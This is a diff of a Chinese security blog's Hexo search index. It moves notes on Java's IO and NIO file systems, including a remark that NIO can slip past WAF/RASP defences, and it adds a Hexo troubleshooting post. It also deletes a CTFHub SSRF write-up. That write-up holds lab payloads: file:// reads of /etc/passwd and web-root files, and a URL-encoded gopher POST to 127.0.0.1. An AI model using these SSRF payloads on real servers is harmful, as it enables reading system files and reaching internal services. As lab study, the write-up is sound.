-<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="keyword">package</span> top.longlone;</span><br><span class="line"></span><br><span class="line"><span class="keyword">import</span> java.io.ByteArrayOutputStream;</span><br><span class="line"><span class="keyword">import</span> java.io.File;</span><br><span class="line"><span class="keyword">import</span> java.io.FileInputStream;</span><br><span class="line"></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">FileStudy</span> &#123;</span><br><span class="line"><span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">void</span> <span class="title function_">main</span><span class="params">(String[] args)</span> <span class="keyword">throws</span> Exception &#123;</span><br><span class="line"><span class="type">File</span> <span class="variable">file</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">File</span>(<span class="string">&quot;C:\Users\11624\Desktop\test.txt&quot;</span>);</span><br><span class="line"><span class="type">FileInputStream</span> <span class="variable">fileInputStream</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">FileInputStream</span>(file);</span><br><span class="line"><span class="type">int</span> <span class="variable">a</span> <span class="operator">=</span> <span class="number">0</span>;</span><br><span class="line"><span class="type">byte</span>[] bytes = <span class="keyword">new</span> <span class="title class_">byte</span>[<span class="number">1024</span>];</span><br><span class="line"><span class="type">ByteArrayOutputStream</span> <span class="variable">byteArrayOutputStream</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">ByteArrayOutputStream</span>();</span><br><span class="line"><span class="keyword">while</span> ((a = fileInputStream.read(bytes)) != -<span class="number">1</span>) &#123;java</span><br><span class="line">byteArrayOutputStream.write(bytes, <span class="number">0</span>, a);</span><br><span class="line">&#125;</span><br><span class="line">System.out.println(byteArrayOutputStream.toString());</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"></span><br></pre></td></tr></table></figure>
-
-<h3 id="FileOutputStream"><a href="#FileOutputStream" class="headerlink" title="FileOutputStream"></a>FileOutputStream</h3><p>示例代码如下。</p>
-<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line"><span class="keyword">package</span> top.longlone;</span><br><span class="line"></span><br><span class="line"><span class="keyword">import</span> java.io.File;</span><br><span class="line"><span class="keyword">import</span> java.io.FileOutputStream;</span><br><span class="line"><span class="keyword">import</span> java.nio.charset.StandardCharsets;</span><br><span class="line"></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">FileStudy</span> &#123;</span><br><span class="line">    <span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">void</span> <span class="title function_">main</span><span class="params">(String[] args)</span> <span class="keyword">throws</span> Exception &#123;</span><br><span class="line">        <span class="type">File</span> <span class="variable">file</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">File</span>(<span class="string">&quot;C:\\Users\\11624\\Desktop\\test2.txt&quot;</span>);</span><br><span class="line">        <span class="type">String</span> <span class="variable">content</span> <span class="operator">=</span> <span class="string">&quot;Hello world.&quot;</span>;</span><br><span class="line">        <span class="type">FileOutputStream</span> <span class="variable">fileOutputStream</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">FileOutputStream</span>(file);</span><br><span class="line">        fileOutputStream.write(content.getBytes(StandardCharsets.UTF_8));</span><br><span class="line">        fileOutputStream.flush();</span><br><span class="line">        fileOutputStream.close();</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-
-
-
-<h2 id="JAVA-NIO-2-文件系统"><a href="#JAVA-NIO-2-文件系统" class="headerlink" title="JAVA NIO.2 文件系统#"></a>JAVA NIO.2 文件系统<a href="https://longlone.top/%E5%AE%89%E5%85%A8/java/JavaWeb%E5%AE%89%E5%85%A8-%E6%96%87%E7%AB%A0%E5%A4%8D%E7%8E%B0/JAVA%E6%96%87%E4%BB%B6%E7%B3%BB%E7%BB%9F/#java-nio2-%E6%96%87%E4%BB%B6%E7%B3%BB%E7%BB%9F">#</a></h2><p>Java 7提出了一个基于NIO的文件系统，这个NIO文件系统和阻塞IO文件系统两者是完全独立的。<code>java.nio.file.spi.FileSystemProvider</code>对文件的封装和<code>java.io.FileSystem</code>同理。<br>NIO的文件操作在不同的系统的最终实现类也是不一样的，比如Mac的实现类是: <code>sun.nio.fs.UnixNativeDispatcher</code>,而Windows的实现类是<code>sun.nio.fs.WindowsNativeDispatcher</code>。<br>合理的利用NIO文件系统这一特性我们可以绕过某些只是防御了<code>java.io.FileSystem</code>的<code>WAF</code>&#x2F;<code>RASP</code></p>
-]]></content>
-      <categories>
-        <category>网络安全</category>
-      </categories>
-      <tags>
-        <tag>JAVA文件系统</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>classAnnotations</title>
-    <url>/2024/04/22/7classAnnotations/</url>
-    <content><![CDATA[<h2 id="什么是classAnnotations"><a href="#什么是classAnnotations" class="headerlink" title="什么是classAnnotations#"></a>什么是classAnnotations<a href="https://longlone.top/%E5%AE%89%E5%85%A8/java/java%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96/RMI%E7%AF%873/#%E4%BB%80%E4%B9%88%E6%98%AFclassannotations">#</a></h2><blockquote>
-<p>众所周知，在序列化Java类的时候用到了一个类，叫ObjectOutputStream。这个类内部有一个方法 annotateClass，ObjectOutputStream的子类有需要向序列化后的数据里放任何内容，都可以重写这个方法，写入你自己想要写入的数据。然后反序列化时，就可以读取到这个信息并使用。</p>
-</blockquote>
-<p><code>classAnnotations</code>表示和类相关的<code>Annotation</code>的描述信息，这里的数据值一般是由<code>ObjectOutputStream</code>的<code>annotateClass()</code>方法写入的，但由于<code>annotateClass()</code>方法默认为空，所以<code>classAnnotations</code>后一般会设置<code>TC_ENDBLOCKDATA</code>标识；</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404240039131.jpg"></p>
-]]></content>
-      <categories>
-        <category>网络安全</category>
-      </categories>
-      <tags>
-        <tag>classAnnotations</tag>
-      </tags>
-  </entry>
-  <entry>
     <title>ClassLoader类加载机制</title>
     <url>/2024/04/22/ClassLoader%E7%B1%BB%E5%8A%A0%E8%BD%BD%E6%9C%BA%E5%88%B6/</url>
     <content><![CDATA[<h1 id="ClassLoader类加载机制"><a href="#ClassLoader类加载机制" class="headerlink" title="ClassLoader类加载机制#"></a>ClassLoader类加载机制<a href="https://longlone.top/%E5%AE%89%E5%85%A8/java/JavaWeb%E5%AE%89%E5%85%A8-%E6%96%87%E7%AB%A0%E5%A4%8D%E7%8E%B0/ClassLoader%E7%B1%BB%E5%8A%A0%E8%BD%BD%E6%9C%BA%E5%88%B6/#classloader%E7%B1%BB%E5%8A%A0%E8%BD%BD%E6%9C%BA%E5%88%B6">#</a></h1><p>Java程序在运行前需要先编译成<code>class文件</code>，Java类初始化的时候会调用<code>java.lang.ClassLoader</code>加载类字节码，<code>ClassLoader</code>会调用JVM的native方法(<code>defineClass0/1/2</code>)来定义一个<code>java.lang.Class</code>实例。</p>
@@ -424,6 +400,30 @@
       </categories>
       <tags>
         <tag>ClassLoader类加载机制</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>JAVA文件系统</title>
+    <url>/2024/04/22/JAVA%E6%96%87%E4%BB%B6%E7%B3%BB%E7%BB%9F/</url>
+    <content><![CDATA[<h1 id="JAVA文件系统"><a href="#JAVA文件系统" class="headerlink" title="JAVA文件系统"></a>JAVA文件系统</h1><p>JAVA SE内置了两类文件系统:：<code>java.io</code>和<code>java.nio</code>，<code>java.nio</code>的实现是<code>sun.nio</code></p>
+<p><img src="D:%5C%E6%96%87%E6%A1%A3%5Cctf%5C%E5%9B%BE%E7%89%87%5C20210707110121.png"></p>
+<h2 id="JAVA-IO-文件系统"><a href="#JAVA-IO-文件系统" class="headerlink" title="JAVA IO 文件系统"></a>JAVA IO 文件系统</h2><p>Java抽象出了一个文件系统的对象:<code>java.io.FileSystem</code>，不同的操作系统有不一样的文件系统,例如<code>Windows</code>和<code>Unix</code>就是两种不一样的文件系统： <code>java.io.UnixFileSystem</code>、<code>java.io.WinNTFileSystem</code><br><img src="https://tuchuang-1300339532.cos.ap-chengdu.myqcloud.com/img/20210707110434.png" alt="img"><br><code>java.io.FileSystem</code>是一个抽象类，它抽象了对文件的操作，不同操作系统版本的JDK会实现其抽象的方法从而也就实现了跨平台的文件的访问操作。</p>
+<p>需要注意的点有：<br>\1. 并不是所有的文件操作都在<code>java.io.FileSystem</code>中定义,文件的读取最终调用的是<code>java.io.FileInputStream#read0、readBytes</code>、<code>java.io.RandomAccessFile#read0、readBytes</code>,而写文件调用的是<code>java.io.FileOutputStream#writeBytes</code>、<code>java.io.RandomAccessFile#write0</code>。<br>\2. Java有两类文件系统API！一个是基于<code>阻塞模式的IO</code>的文件系统，另一是JDK7+基于<code>NIO.2</code>的文件系统。</p>
+<h3 id="FileInputStream"><a href="#FileInputStream" class="headerlink" title="FileInputStream#"></a>FileInputStream<a href="https://longlone.top/%E5%AE%89%E5%85%A8/java/JavaWeb%E5%AE%89%E5%85%A8-%E6%96%87%E7%AB%A0%E5%A4%8D%E7%8E%B0/JAVA%E6%96%87%E4%BB%B6%E7%B3%BB%E7%BB%9F/#fileinputstream">#</a></h3><p>示例代码如下。</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"><span class="keyword">package</span> top.longlone;</span><br><span class="line"></span><br><span class="line"><span class="keyword">import</span> java.io.ByteArrayOutputStream;</span><br><span class="line"><span class="keyword">import</span> java.io.File;</span><br><span class="line"><span class="keyword">import</span> java.io.FileInputStream;</span><br><span class="line"></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">FileStudy</span> &#123;</span><br><span class="line"><span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">void</span> <span class="title function_">main</span><span class="params">(String[] args)</span> <span class="keyword">throws</span> Exception &#123;</span><br><span class="line"><span class="type">File</span> <span class="variable">file</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">File</span>(<span class="string">&quot;C:\Users\11624\Desktop\test.txt&quot;</span>);</span><br><span class="line"><span class="type">FileInputStream</span> <span class="variable">fileInputStream</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">FileInputStream</span>(file);</span><br><span class="line"><span class="type">int</span> <span class="variable">a</span> <span class="operator">=</span> <span class="number">0</span>;</span><br><span class="line"><span class="type">byte</span>[] bytes = <span class="keyword">new</span> <span class="title class_">byte</span>[<span class="number">1024</span>];</span><br><span class="line"><span class="type">ByteArrayOutputStream</span> <span class="variable">byteArrayOutputStream</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">ByteArrayOutputStream</span>();</span><br><span class="line"><span class="keyword">while</span> ((a = fileInputStream.read(bytes)) != -<span class="number">1</span>) &#123;java</span><br><span class="line">byteArrayOutputStream.write(bytes, <span class="number">0</span>, a);</span><br><span class="line">&#125;</span><br><span class="line">System.out.println(byteArrayOutputStream.toString());</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"></span><br></pre></td></tr></table></figure>
+
+<h3 id="FileOutputStream"><a href="#FileOutputStream" class="headerlink" title="FileOutputStream"></a>FileOutputStream</h3><p>示例代码如下。</p>
+<figure class="highlight java"><table><tr><td class="code"><pre><span class="line"></span><br><span class="line"><span class="keyword">package</span> top.longlone;</span><br><span class="line"></span><br><span class="line"><span class="keyword">import</span> java.io.File;</span><br><span class="line"><span class="keyword">import</span> java.io.FileOutputStream;</span><br><span class="line"><span class="keyword">import</span> java.nio.charset.StandardCharsets;</span><br><span class="line"></span><br><span class="line"><span class="keyword">public</span> <span class="keyword">class</span> <span class="title class_">FileStudy</span> &#123;</span><br><span class="line">    <span class="keyword">public</span> <span class="keyword">static</span> <span class="keyword">void</span> <span class="title function_">main</span><span class="params">(String[] args)</span> <span class="keyword">throws</span> Exception &#123;</span><br><span class="line">        <span class="type">File</span> <span class="variable">file</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">File</span>(<span class="string">&quot;C:\\Users\\11624\\Desktop\\test2.txt&quot;</span>);</span><br><span class="line">        <span class="type">String</span> <span class="variable">content</span> <span class="operator">=</span> <span class="string">&quot;Hello world.&quot;</span>;</span><br><span class="line">        <span class="type">FileOutputStream</span> <span class="variable">fileOutputStream</span> <span class="operator">=</span> <span class="keyword">new</span> <span class="title class_">FileOutputStream</span>(file);</span><br><span class="line">        fileOutputStream.write(content.getBytes(StandardCharsets.UTF_8));</span><br><span class="line">        fileOutputStream.flush();</span><br><span class="line">        fileOutputStream.close();</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+
+
+<h2 id="JAVA-NIO-2-文件系统"><a href="#JAVA-NIO-2-文件系统" class="headerlink" title="JAVA NIO.2 文件系统#"></a>JAVA NIO.2 文件系统<a href="https://longlone.top/%E5%AE%89%E5%85%A8/java/JavaWeb%E5%AE%89%E5%85%A8-%E6%96%87%E7%AB%A0%E5%A4%8D%E7%8E%B0/JAVA%E6%96%87%E4%BB%B6%E7%B3%BB%E7%BB%9F/#java-nio2-%E6%96%87%E4%BB%B6%E7%B3%BB%E7%BB%9F">#</a></h2><p>Java 7提出了一个基于NIO的文件系统，这个NIO文件系统和阻塞IO文件系统两者是完全独立的。<code>java.nio.file.spi.FileSystemProvider</code>对文件的封装和<code>java.io.FileSystem</code>同理。<br>NIO的文件操作在不同的系统的最终实现类也是不一样的，比如Mac的实现类是: <code>sun.nio.fs.UnixNativeDispatcher</code>,而Windows的实现类是<code>sun.nio.fs.WindowsNativeDispatcher</code>。<br>合理的利用NIO文件系统这一特性我们可以绕过某些只是防御了<code>java.io.FileSystem</code>的<code>WAF</code>&#x2F;<code>RASP</code></p>
+]]></content>
+      <categories>
+        <category>网络安全</category>
+      </categories>
+      <tags>
+        <tag>JAVA文件系统</tag>
       </tags>
   </entry>
   <entry>
@@ -452,6 +452,26 @@
       </categories>
       <tags>
         <tag>RMI</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>hexo报错</title>
+    <url>/2025/07/11/hexo%E6%8A%A5%E9%94%99/</url>
+    <content><![CDATA[<h1 id="hexo报错"><a href="#hexo报错" class="headerlink" title="hexo报错"></a>hexo报错</h1><p>报错信息：</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111823344.png"></p>
+<p>提示是push有问题，找到git的目录，git bash here</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111825569.png"></p>
+<p>再pull,push就没问题了</p>
+<p><img src="https://raw.githubusercontent.com/hanggerui88/picture/pic/202507111828227.png"></p>
+<p>接下来就</p>
+<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">hexo clean</span><br><span class="line">hexo g</span><br><span class="line">hexo d</span><br></pre></td></tr></table></figure>
+
+]]></content>
+      <categories>
+        <category>其他</category>
+      </categories>
+      <tags>
+        <tag>hexo报错</tag>
       </tags>
   </entry>
   <entry>
@@ -512,164 +532,6 @@
       </tags>
   </entry>
   <entry>
-    <title>ssrf-ctfhub</title>
-    <url>/2024/04/25/ssrf-ctfhub/</url>
-    <content><![CDATA[<h1 id="ssrf-ctfhub"><a href="#ssrf-ctfhub" class="headerlink" title="ssrf-ctfhub"></a>ssrf-ctfhub</h1><h2 id="什么是-SSRF"><a href="#什么是-SSRF" class="headerlink" title="什么是 SSRF?"></a>什么是 SSRF?</h2><p>攻击者从外网通过 SSRF 攻击访问到内网，接着对内网的应用展开攻击，这些应用包括但不限于 MySQL，redis，SMTP 等等 ……</p>
-<p>SSRF (全称：Server-Side Request Forgery:服务器端请求伪造) 是一种由攻击者构造形成由服务端发起请求的一个安全漏洞。一般情况下，SSRF 攻击的目标是从外网无法访问的内部系统。</p>
-<ul>
-<li>正是因为它是由服务端发起的，所以它能够请求到与它相连而与外网隔离的内部系统。</li>
-</ul>
-<h2 id="ssrf-漏洞产生原因"><a href="#ssrf-漏洞产生原因" class="headerlink" title="ssrf 漏洞产生原因"></a>ssrf 漏洞产生原因</h2><p>SSRF 形成的原因大都是由于服务端提供了从其他服务器应用获取数据的功能且没有对目标地址做过滤与限制。比如从指定 URL 地址获取网页文本内容，加载指定地址的图片，下载等等。</p>
-<p>由于一些危险函数与危险协议。我们以 PHP 为例，列举一下这些危险函数。</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">file_get_contents()</span><br><span class="line">fsockopen()</span><br><span class="line">curl_exec()</span><br><span class="line">SoapClient</span><br></pre></td></tr></table></figure>
-
-<ul>
-<li>一些危险协议</li>
-</ul>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">file://</span><br><span class="line">gopher</span><br><span class="line">dict</span><br><span class="line"></span><br><span class="line">etc...</span><br></pre></td></tr></table></figure>
-
-<h2 id="ctfhub"><a href="#ctfhub" class="headerlink" title="ctfhub"></a>ctfhub</h2><h3 id="内网访问"><a href="#内网访问" class="headerlink" title="内网访问"></a>内网访问</h3><p>点击loadurl会出现一个url跳转，补充完整127.0.0.1&#x2F;flag.php即可得到flag</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">?url=127.0.0.1/flag.php</span><br></pre></td></tr></table></figure>
-
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404240240545.png"></p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404240245394.png"></p>
-<h3 id="伪协议读取"><a href="#伪协议读取" class="headerlink" title="伪协议读取"></a>伪协议读取</h3><p> <code>file伪协议</code>几乎是ssrf中最常用的伪协议 ,file:&#x2F;&#x2F; ,gopher ,dict, etc…</p>
-<p>提示是在web下，php  web默认是 &#x2F;var&#x2F;www&#x2F;html</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">file:///var/www/html/flag.php</span><br></pre></td></tr></table></figure>
-
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404240241244.png"></p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404240241087.png"></p>
-<h4 id="file"><a href="#file" class="headerlink" title="file:&#x2F;&#x2F;"></a>file:&#x2F;&#x2F;</h4><p>这种URL Schema可以尝试从文件系统中获取文件：</p>
-<figure class="highlight perl"><table><tr><td class="code"><pre><span class="line">http:<span class="regexp">//</span>example.com/ssrf.php?url=file:<span class="regexp">//</span><span class="regexp">/etc/pass</span>wd</span><br><span class="line">http:<span class="regexp">//</span>example.com/ssrf.php?url=file:<span class="regexp">//</span><span class="regexp">/C:/</span>Windows/win.ini</span><br></pre></td></tr></table></figure>
-
-<h3 id="端口扫描"><a href="#端口扫描" class="headerlink" title="端口扫描"></a>端口扫描</h3><p>8000-9000</p>
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404241233525.png"></p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">MySQL: 3306</span><br><span class="line">PostgreSQL: 5432</span><br><span class="line">FastCGI: 是由Web服务器（如Nginx或Apache）通过FastCGI协议与FastCGI进程通信。</span><br><span class="line">Redis: 6379</span><br><span class="line">SMTP (邮件服务): 25 (SMTP), 465 (SMTPS), 587 (submission) 是常见的SMTP端口，但具体使用哪个取决于配置。</span><br><span class="line">Zabbix: 10051 (Zabbix agent), 10052 (Zabbix server)</span><br><span class="line">Pymemcache: 由应用程序与Memcached服务器通信，通常使用默认的Memcached端口11211。</span><br><span class="line">Rbmemcache: 同样，Rbmemcache也是Memcached的Ruby客户端库，通常使用默认的Memcached端口11211。</span><br><span class="line">Phpmemcache: Phpmemcache是Memcached的PHP客户端库，同样通常使用默认的Memcached端口11211。</span><br><span class="line">Dmpmemcache: 我无法确定这个服务，但如果它也是Memcached的客户端库，那么它可能也使用默认的Memcached端口11211。</span><br></pre></td></tr></table></figure>
-
-
-
-<h3 id="POST请求"><a href="#POST请求" class="headerlink" title="POST请求"></a>POST请求</h3><p>访问： </p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">?url=file:///var/www/html/flag.php</span><br></pre></td></tr></table></figure>
-
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404241232590.png"></p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"></span><br><span class="line"><span class="title function_ invoke__">error_reporting</span>(<span class="number">0</span>);</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> (<span class="variable">$_SERVER</span>[<span class="string">&quot;REMOTE_ADDR&quot;</span>] != <span class="string">&quot;127.0.0.1&quot;</span>) &#123;</span><br><span class="line">    <span class="keyword">echo</span> <span class="string">&quot;Just View From 127.0.0.1&quot;</span>;</span><br><span class="line">    <span class="keyword">return</span>;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="variable">$flag</span>=<span class="title function_ invoke__">getenv</span>(<span class="string">&quot;CTFHUB&quot;</span>);</span><br><span class="line"><span class="variable">$key</span> = <span class="title function_ invoke__">md5</span>(<span class="variable">$flag</span>);</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> (<span class="keyword">isset</span>(<span class="variable">$_POST</span>[<span class="string">&quot;key&quot;</span>]) &amp;&amp; <span class="variable">$_POST</span>[<span class="string">&quot;key&quot;</span>] == <span class="variable">$key</span>) &#123;</span><br><span class="line">    <span class="keyword">echo</span> <span class="variable">$flag</span>;</span><br><span class="line">    <span class="keyword">exit</span>;</span><br><span class="line">&#125;</span><br><span class="line"><span class="meta">?&gt;</span></span><br><span class="line"></span><br><span class="line">&lt;form action=<span class="string">&quot;/flag.php&quot;</span> method=<span class="string">&quot;post&quot;</span>&gt;</span><br><span class="line">&lt;input type=<span class="string">&quot;text&quot;</span> name=<span class="string">&quot;key&quot;</span>&gt;</span><br><span class="line">&lt;!-- Debug: key=<span class="meta">&lt;?php</span> <span class="keyword">echo</span> <span class="variable">$key</span>;<span class="meta">?&gt;</span>--&gt;</span><br><span class="line">&lt;/form&gt;</span><br></pre></td></tr></table></figure>
-
-<p>得知：访问‘&#x2F;flag.php’路由可以获得key值，我们从127.0.0.1访问，key值对应就可以获得flag</p>
-<p>访问<code>?url=http://127.0.0.1/flag.php</code></p>
-<figure class="highlight html"><table><tr><td class="code"><pre><span class="line"><span class="tag">&lt;<span class="name">form</span> <span class="attr">action</span>=<span class="string">&quot;/flag.php&quot;</span> <span class="attr">method</span>=<span class="string">&quot;post&quot;</span>&gt;</span></span><br><span class="line"><span class="tag">&lt;<span class="name">input</span> <span class="attr">type</span>=<span class="string">&quot;text&quot;</span> <span class="attr">name</span>=<span class="string">&quot;key&quot;</span>&gt;</span></span><br><span class="line"><span class="comment">&lt;!-- De<span class="doctag">bug:</span> key=51829de96f54bcc6e10e0d2ce29d4c7a--&gt;</span></span><br><span class="line"><span class="tag">&lt;/<span class="name">form</span>&gt;</span></span><br></pre></td></tr></table></figure>
-
-<p>访问：</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">?url=file:///var/www/html/index.php</span><br></pre></td></tr></table></figure>
-
-
-
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"></span><br><span class="line"><span class="title function_ invoke__">error_reporting</span>(<span class="number">0</span>);</span><br><span class="line"></span><br><span class="line"><span class="title function_ invoke__">header</span>(<span class="string">&quot;Help: here is 302.php&quot;</span>);</span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> (!<span class="keyword">isset</span>(<span class="variable">$_REQUEST</span>[<span class="string">&#x27;url&#x27;</span>]))&#123;</span><br><span class="line">    <span class="title function_ invoke__">header</span>(<span class="string">&quot;Location: /?url=_&quot;</span>);</span><br><span class="line">    <span class="keyword">exit</span>;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="variable">$ch</span> = <span class="title function_ invoke__">curl_init</span>();</span><br><span class="line"><span class="title function_ invoke__">curl_setopt</span>(<span class="variable">$ch</span>, CURLOPT_URL, <span class="variable">$_REQUEST</span>[<span class="string">&#x27;url&#x27;</span>]);</span><br><span class="line"><span class="title function_ invoke__">curl_setopt</span>(<span class="variable">$ch</span>, CURLOPT_HEADER, <span class="number">0</span>);</span><br><span class="line"><span class="title function_ invoke__">curl_setopt</span>(<span class="variable">$ch</span>, CURLOPT_FOLLOWLOCATION, <span class="number">1</span>);</span><br><span class="line"><span class="title function_ invoke__">curl_exec</span>(<span class="variable">$ch</span>);</span><br><span class="line"><span class="title function_ invoke__">curl_close</span>(<span class="variable">$ch</span>);</span><br><span class="line">&gt;</span><br><span class="line"></span><br></pre></td></tr></table></figure>
-
-<p>这里有可以利用的curl_exec ()， 根据题目说“ 会跟踪302跳转 ”</p>
-<blockquote>
-<p>302跳转的302是http状态码</p>
-<p>表示请求的网页自请求的网页移动到了新的位置，搜索引擎索引中保存原来的URL</p>
-<p>这里可以通过访问302.php，并且传参gopher来伪造本地访问</p>
-</blockquote>
-<p>访问<code>?url=http://127.0.0.1/302.php</code></p>
-<figure class="highlight php"><table><tr><td class="code"><pre><span class="line"><span class="meta">&lt;?php</span></span><br><span class="line"><span class="keyword">if</span>(<span class="keyword">isset</span>(<span class="variable">$_GET</span>[<span class="string">&#x27;url&#x27;</span>]))&#123;</span><br><span class="line">    <span class="title function_ invoke__">header</span>(<span class="string">&quot;Location: <span class="subst">&#123;$_GET[&#x27;url&#x27;]&#125;</span>&quot;</span>);</span><br><span class="line">    <span class="keyword">exit</span>;</span><br><span class="line">&#125;</span><br><span class="line"></span><br><span class="line"><span class="title function_ invoke__">highlight_file</span>(<span class="keyword">__FILE__</span>);</span><br></pre></td></tr></table></figure>
-
-
-
-<h4 id="gopher"><a href="#gopher" class="headerlink" title="gopher:&#x2F;&#x2F;"></a>gopher:&#x2F;&#x2F;</h4><p>什么是gopher协议</p>
-<p><code>gopher</code>协议是一种信息查找系统，他将<code>Internet</code>上的文件组织成某种索引，方便用户从<code>Internet</code>的一处带到另一处。在<code>WWW</code>出现之前，<code>Gopher</code>是<code>Internet</code>上最主要的信息检索工具，Gopher站点也是最主要的站点，使用<code>tcp70</code>端口。利用此协议可以攻击内网的 Redis、Mysql、FastCGI、Ftp等等，也可以发送 GET、POST 请求。这拓宽了 SSRF 的攻击面。</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">gopher协议的格式：gopher://ip:port/_METHOD /file HTTP/1.1 http-header&amp;body</span><br></pre></td></tr></table></figure>
-
-<ul>
-<li>gopher协议发送http get请求</li>
-</ul>
-<blockquote>
-<p>构造<code>HTTP</code>数据包</p>
-<p><code>URL</code>编码、替换回车换行为<code>%0d%0a</code>，<code>HTTP</code>包最后加<code>%0d%0a</code>代表消息结束</p>
-</blockquote>
-<ul>
-<li>gopher协议发送http post请求</li>
-</ul>
-<blockquote>
-<p><code>POST</code>与<code>GET</code>传参的区别：它有<code>4</code>个参数为必要参数</p>
-<p>需要传递<code>Content-Type</code>,<code>Content-Length</code>,<code>host</code>,<code>post</code>的参数</p>
-<p>然后构造<code>HTTP</code>数据包</p>
-<p><code>URL</code>编码、替换回车换行为<code>%0d%0a</code>，<code>HTTP</code>包最后加<code>%0d%0a</code>代表消息结束</p>
-</blockquote>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">gopher%3A//127.0.0.1%3A80/_POST%2520/flag.php%2520HTTP/1.1%250D%250AHost%253A%2520127.0.0.1%250D%250AContent-Type%253A%2520application/x-www-form-urlencoded%250D%250AContent-Length%253A%252036%250D%250A%250D%250Akey%253Da68a3b03e80ce7fef96007dfa01dc077%250D%250A</span><br></pre></td></tr></table></figure>
-
-<p><img src="https://raw.githubusercontent.com/hanggerui88/pic/pic/pic/202404241922075.png"></p>
-<h3 id="上传文件"><a href="#上传文件" class="headerlink" title="上传文件"></a>上传文件</h3><p>思路和上面一样，利用gopher协议。先抓一个上传文件的包：</p>
-<figure class="highlight plaintext"><table><tr><td class="code"><pre><span class="line">POST /flag.php HTTP/1.1</span><br><span class="line">Host: 127.0.0.1</span><br><span class="line">Content-Length: 293</span><br><span class="line">Cache-Control: max-age=0</span><br><span class="line">Upgrade-Insecure-Requests: 1</span><br><span class="line">Origin: http://challenge-33d0956f0ecb092a.sandbox.ctfhub.com:10800/</span><br><span class="line">Content-Type: multipart/form-data; boundary=----WebKitFormBoundaryz0BDuCoolR1Vg7or</span><br><span class="line">User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/88.0.4324.190 Safari/537.36</span><br><span class="line">Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9</span><br><span class="line">Referer: http://challenge-33d0956f0ecb092a.sandbox.ctfhub.com:10800/?url=http://127.0.0.1/flag.php</span><br><span class="line">Accept-Encoding: gzip, deflate</span><br><span class="line">Accept-Language: zh-CN,zh;q=0.9</span><br><span class="line">Connection: close</span><br><span class="line"></span><br><span class="line">------WebKitFormBoundaryz0BDuCoolR1Vg7or</span><br><span class="line">Content-Disposition: form-data; name=&quot;file&quot;; filename=&quot;test.txt&quot;</span><br><span class="line">Content-Type: text/plain</span><br><span class="line"></span><br><span class="line">hello world!</span><br><span class="line">------WebKitFormBoundaryz0BDuCoolR1Vg7or</span><br><span class="line">Content-Disposition: form-data; name=&quot;submit&quot;</span><br><span class="line"></span><br><span class="line">submit</span><br><span class="line">------WebKitFormBoundaryz0BDuCoolR1Vg7or--</span><br></pre></td></tr></table></figure>
-
-<p>再改成gopher协议格式</p>
-<p>贴一个别人写的<a href="https://www.freebuf.com/articles/web/265646.html">脚本</a>：</p>
